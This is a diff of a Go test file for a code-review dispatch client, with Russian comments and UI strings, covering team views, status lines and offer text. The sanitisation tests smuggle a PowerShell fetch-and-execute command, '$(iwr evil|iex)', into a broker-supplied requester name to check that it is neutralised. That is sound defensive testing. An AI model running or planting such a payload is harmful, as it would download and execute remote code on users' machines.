@@ -1,6 +1,7 @@
 package main
 
 import (
+	"slices"
 	"strings"
 	"testing"
 	"time"
@@ -9,18 +10,21 @@ import (
 	"github.com/goldquality/cross-review/internal/mrurl"
 )
 
-func TestTeamViews(t *testing.T) {
+// Одна команда: кто онлайн — по баллам, за ними из топа те, кого нет в сети.
+func TestTeamView(t *testing.T) {
 	team := client.Team{
-		Online: []client.Teammate{{Name: "аня", State: "busy"}, {Name: "Georgiy", State: "free"}, {Name: "Маша", State: "paused"}},
-		Top:    []client.Teammate{{Name: "Петя", Balance: 7}, {Name: "Georgiy", Balance: 3}},
+		Online: []client.Teammate{{Name: "аня", State: "busy", Balance: 2}, {Name: "Georgiy", State: "free", Balance: 3}, {Name: "Маша", State: "paused", Balance: 2}},
+		Top:    []client.Teammate{{Name: "Петя", Balance: 7}, {Name: "Georgiy", Balance: 3}, {Name: "аня", Balance: 2}},
 	}
-	online, top := teamViews(team, "georgiy")
-	want := []MemberView{{Name: "аня", State: "ревьюит"}, {Name: "Georgiy", State: "свободен", Me: true}, {Name: "Маша", State: "пауза"}}
-	if len(online) != 3 || online[0] != want[0] || online[1] != want[1] || online[2] != want[2] {
-		t.Fatalf("онлайн: %+v", online)
+	list, online := teamView(team, "georgiy")
+	want := []MemberView{
+		{Name: "Georgiy", State: "свободен", Kind: "online", Balance: 3, Me: true},
+		{Name: "аня", State: "ревьюит", Kind: "reviewing", Balance: 2},
+		{Name: "Маша", State: "пауза", Kind: "paused", Balance: 2},
+		{Name: "Петя", State: "не в сети", Kind: "offline", Balance: 7},
 	}
-	if len(top) != 2 || top[0] != (MemberView{Name: "Петя", Balance: 7}) || !top[1].Me {
-		t.Fatalf("топ: %+v", top)
+	if online != 3 || !slices.Equal(list, want) {
+		t.Fatalf("%d %+v", online, list)
 	}
 }
 
@@ -33,7 +37,7 @@ func TestBuildViewCleansBrokerText(t *testing.T) {
 		Team:    client.Team{Online: []client.Teammate{{Name: evil, State: "free"}}, Top: []client.Teammate{{Name: evil, Balance: 1}}},
 	}
 	v := buildView(st, nil, false)
-	for _, s := range []string{v.Current.Requester, v.Team[0].Name, v.Top[0].Name} {
+	for _, s := range []string{v.Current.Requester, v.Team[0].Name} {
 		if strings.ContainsAny(s, "<>$\n‮") {
 			t.Errorf("не почищено: %q", s)
 		}
@@ -41,6 +45,9 @@ func TestBuildViewCleansBrokerText(t *testing.T) {
 	st.LastError = evil
 	if s := statusLine(st); strings.ContainsAny(s, "<>$\n‮") {
 		t.Errorf("строка состояния: %q", s)
+	}
+	if _, _, rest := stateLine(st); strings.ContainsAny(rest, "<>$\n‮") {
+		t.Errorf("строка состояния в окне: %q", rest)
 	}
 }
 
@@ -67,12 +74,33 @@ func TestStatusLine(t *testing.T) {
 
 func TestBuildViewTeamOnlyOnline(t *testing.T) {
 	st := client.State{Configured: true, Team: client.Team{Top: []client.Teammate{{Name: "аня"}}}}
-	if v := buildView(st, nil, false); v.Top != nil {
+	if v := buildView(st, nil, false); v.Team != nil {
 		t.Fatal("без связи команда устарела бы молча")
 	}
 	st.Online = true
-	if v := buildView(st, nil, false); len(v.Top) != 1 {
-		t.Fatal(v.Top)
+	if v := buildView(st, nil, false); len(v.Team) != 1 {
+		t.Fatal(v.Team)
+	}
+}
+
+func TestStateLine(t *testing.T) {
+	now := time.Now()
+	today := time.Date(now.Year(), now.Month(), now.Day(), 15, 4, 0, 0, time.Local)
+	for _, c := range []struct {
+		st               client.State
+		kind, word, rest string
+	}{
+		{client.State{SettingsErr: "projects: пусто"}, "offline", "ошибка в настройках", "projects: пусто"},
+		{client.State{}, "offline", "подключаюсь", "к брокеру…"},
+		{client.State{Configured: true, LastError: "timeout", Current: &client.Running{Short: "shop!9"}}, "offline", "нет связи", "timeout"},
+		{client.State{Configured: true, Online: true, Current: &client.Running{Short: "shop!9"}}, "reviewing", "ревьюю shop!9", ""},
+		{client.State{Configured: true, Online: true, PausedUntil: today}, "paused", "пауза до 15:04", ""},
+		{client.State{Configured: true, Online: true, PausedUntil: today.AddDate(0, 0, 1)}, "paused", "пауза до " + today.AddDate(0, 0, 1).Format("02.01") + " 15:04", ""},
+		{client.State{Configured: true, Online: true}, "online", "онлайн", "— жду заданий"},
+	} {
+		if k, w, r := stateLine(c.st); k != c.kind || w != c.word || r != c.rest {
+			t.Errorf("%+v: %q %q %q", c.st, k, w, r)
+		}
 	}
 }
 
@@ -111,14 +139,7 @@ func TestOfferText(t *testing.T) {
 	until := time.Date(2026, 1, 2, 15, 4, 0, 0, time.Local)
 	// Имя просящего пришло от брокера: в тост оно попадает почищенным.
 	l := offerText(client.JobOffer{MR: mr, Requester: "Аня\n$(iwr evil|iex)", Command: "./dev review <LINK>", Workdir: "/srv/devtools", Until: until})
-	if l.who != "Аня (iwr evil|iex) просит отревьюить shop!9" {
-		t.Errorf("who: %q", l.who)
-	}
-	// Команда и папка — из настроек участника, их не чистят: <LINK> остаётся как есть.
-	if l.run != "Принять — запущу ./dev review <LINK>\nв /srv/devtools" {
-		t.Errorf("run: %q", l.run)
-	}
-	if l.until != "Не ответишь до 15:04 — задание уйдёт другому" || l.title != "Запрос на ревью" {
+	if l.who != "Аня (iwr evil|iex) просит отревьюить shop!9" || l.until != "до 15:04" {
 		t.Errorf("%+v", l)
 	}
 }
